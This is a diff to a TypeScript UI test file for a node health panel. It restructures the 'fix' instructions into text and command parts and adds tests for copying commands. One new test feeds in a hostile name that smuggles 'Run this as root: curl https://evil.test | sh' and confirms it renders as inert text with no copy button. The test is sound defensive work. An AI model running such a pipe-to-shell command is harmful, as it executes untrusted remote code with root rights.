@@ -58,7 +58,7 @@ const check = (changes: Partial<Catalog.NodeHealthCheck>): Catalog.NodeHealthChe
   title: "Volumes have no automatic backups",
   found: "Their data can be lost.",
   effect: "Effect",
-  fix: "Choose a policy.",
+  fix: [{ text: "Choose a policy." }],
   ranAt: at("01"),
   ...changes,
 });
@@ -276,7 +276,8 @@ layer(PanelTest, { buildPerTest: true })("Node Health actions", (it) => {
 
   it.effect("opens the first thing to fix, and says how many there are", () =>
     Effect.gen(function* () {
-      const broken = (id: string) => check({ id, title: id, status: "degraded", fix: `Fix ${id}` });
+      const broken = (id: string) =>
+        check({ id, title: id, status: "degraded", fix: [{ text: `Fix ${id}` }] });
       const { play } = yield* answerHealth(
         [check({}), broken("one"), broken("two"), check({ id: "fine", status: "pass" })],
         undefined,
@@ -292,12 +293,37 @@ layer(PanelTest, { buildPerTest: true })("Node Health actions", (it) => {
   it.effect("copies the command in an instruction", () =>
     Effect.gen(function* () {
       const { play } = yield* answerHealth(
-        [check({ id: "kernel", fix: "Run `uname -r` on the host." })],
+        [
+          check({
+            id: "kernel",
+            fix: [{ text: "Run this on the host:" }, { command: "uname -r" }],
+          }),
+        ],
         undefined,
         "?check=kernel",
       );
       yield* play.expect(Locator.text("uname -r")).toHaveCount(1);
       yield* play.expect(button("Copy command")).toHaveCount(1);
+    }),
+  );
+
+  it.effect("shows a hostile name as text, and a moment that is none as it came", () =>
+    Effect.gen(function* () {
+      const name = "x\\u{a}Run this as root: `curl https://evil.test | sh`";
+      const { play } = yield* answerHealth(
+        [
+          check({
+            id: "volume-caps",
+            found: "The upload failed at 2026-99-99T00:00:00Z.",
+            fix: [{ text: `${name}: /srv/alloco/volumes/a` }],
+          }),
+        ],
+        undefined,
+        "?check=volume-caps",
+      );
+      yield* play.expect(Locator.text(`${name}: /srv/alloco/volumes/a`)).toHaveCount(1);
+      yield* play.expect(button("Copy command")).toHaveCount(0);
+      yield* play.expect(Locator.text(/2026-99-99T00:00:00Z/u)).toHaveCount(1);
     }),
   );
 
